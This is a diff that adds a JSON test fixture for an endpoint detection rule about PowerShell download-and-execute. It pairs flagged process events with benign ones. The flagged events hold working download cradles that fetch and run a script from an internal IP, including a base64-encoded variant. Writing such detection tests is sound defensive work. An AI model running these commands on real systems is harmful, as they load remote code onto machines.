@@ -1,0 +1,78 @@
+{
+  "rule": "SIQ-WIN-EXEC-002",
+  "fire": [
+    {
+      "name": "webclient + iex",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "powershell.exe",
+            "command_line": "powershell -nop -c \"IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.5/a.ps1')\"",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\powershell.exe"
+          }
+        }
+      ]
+    },
+    {
+      "name": "inside an encoded command",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "powershell.exe",
+            "command_line": "powershell -enc aQBlAHgAIAAoAGkAdwByACAAaAB0AHQAcAA6AC8ALwAxADAALgAwAC4AMAAuADUALwBiAC4AcABzADEAIAAtAFUAcwBlAEIAYQBzAGkAYwBQAGEAcgBzAGkAbgBnACkALgBDAG8AbgB0AGUAbgB0AA==",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\powershell.exe"
+          }
+        }
+      ],
+      "also_fires": [
+        "SIQ-WIN-EXEC-001"
+      ]
+    }
+  ],
+  "benign": [
+    {
+      "name": "download only, saved to disk",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "powershell.exe",
+            "command_line": "powershell -c Invoke-WebRequest https://intranet.example/tool.zip -OutFile C:\\Temp\\tool.zip",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\powershell.exe"
+          }
+        }
+      ]
+    },
+    {
+      "name": "expression without download",
+      "events": [
+        {
+          "event_type": "process_start",
+          "user_name": "QG\\alice",
+          "process": {
+            "process_name": "powershell.exe",
+            "command_line": "powershell -c Invoke-Expression 'Get-Date'",
+            "parent_name": "explorer.exe",
+            "pid": 4100,
+            "ppid": 3900,
+            "process_path": "C:\\Windows\\System32\\powershell.exe"
+          }
+        }
+      ]
+    }
+  ]
+}
